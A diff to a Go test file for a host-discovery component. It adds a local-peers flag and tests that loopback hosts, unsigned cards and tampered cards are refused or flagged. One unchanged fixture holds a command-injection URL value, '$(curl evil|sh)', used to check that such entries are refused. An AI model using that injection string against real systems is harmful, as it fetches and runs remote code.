@@ -141,6 +141,7 @@ func TestDiscoverDelistsPerHost(t *testing.T) {
 	a.set("alpha", a.password(t, "alpha"))
 	b.set("beta", b.password(t, "beta"))
 	x := quiet(New(t.TempDir(), func() ([]string, error) { return []string{a.srv.URL, b.srv.URL}, nil }))
+	x.LocalPeers = true
 	ctx := context.Background()
 	x.Discover(ctx)
 	if got := handles(x); got != "alpha,beta" && got != "beta,alpha" {
@@ -168,6 +169,7 @@ func TestHostStatuses(t *testing.T) {
 	a.set("gamma", a.password(t, "gamma"))
 	b.set("beta", b.password(t, "beta"))
 	x := quiet(New(t.TempDir(), func() ([]string, error) { return []string{a.srv.URL, b.srv.URL + "/", a.srv.URL}, nil }))
+	x.LocalPeers = true
 	if got := x.HostStatuses(); len(got) != 0 {
 		t.Fatalf("before the first read: %+v", got)
 	}
@@ -216,6 +218,7 @@ func TestDiscoverRefusesWhatAHostCantList(t *testing.T) {
 	b.set("shell", map[string]any{"swarm": b.swarm(t, "shell"), "url": b.srv.URL + "/s/x$(curl evil|sh)",
 		"join_mode": "open"})
 	x := quiet(New(filepath.Join(root, "x", "index"), func() ([]string, error) { return []string{a.srv.URL, b.srv.URL}, nil }))
+	x.LocalPeers = true
 	ctx, cancel := context.WithCancel(context.Background())
 	defer cancel()
 	x.Discover(ctx)
@@ -244,6 +247,7 @@ func TestDiscoverListsUnsignedCards(t *testing.T) {
 	a.set("forged", a.password(t, "forged"))
 	a.setMode("forged", "tampered")
 	x := New(t.TempDir(), func() ([]string, error) { return []string{a.srv.URL}, nil })
+	x.LocalPeers = true
 	var logged strings.Builder
 	x.Log = log.New(&logged, "", 0)
 	ctx := context.Background()
@@ -267,18 +271,21 @@ func TestCheckHostOnlineWarnsOnUnsignedCards(t *testing.T) {
 	a := newFakeHost(t)
 	a.set("alpha", a.password(t, "alpha"))
 	ctx := context.Background()
-	if warnings, err := CheckHostOnline(ctx, a.srv.URL); err != nil || len(warnings) != 0 {
+	if _, err := CheckHostOnline(ctx, a.srv.URL, false); err == nil || !strings.Contains(err.Error(), refusedPeer) {
+		t.Fatalf("a host on loopback is checked only when local: %v", err)
+	}
+	if warnings, err := CheckHostOnline(ctx, a.srv.URL, true); err != nil || len(warnings) != 0 {
 		t.Fatalf("a host with a signed card: %v %v", warnings, err)
 	}
 	a.set("old", a.password(t, "old"))
 	a.setMode("old", "unsigned")
-	warnings, err := CheckHostOnline(ctx, a.srv.URL)
+	warnings, err := CheckHostOnline(ctx, a.srv.URL, true)
 	if err != nil || len(warnings) != 1 || !strings.Contains(warnings[0], "old ("+a.srv.URL+"/s/old) isn't signed") {
 		t.Fatalf("a host with an unsigned card: %q %v", warnings, err)
 	}
 	a.set("forged", a.password(t, "forged"))
 	a.setMode("forged", "tampered")
-	if _, err := CheckHostOnline(ctx, a.srv.URL); err == nil || !strings.Contains(err.Error(), "doesn't check out") {
+	if _, err := CheckHostOnline(ctx, a.srv.URL, true); err == nil || !strings.Contains(err.Error(), "doesn't check out") {
 		t.Fatalf("a host with a tampered signed card passed: %v", err)
 	}
 }
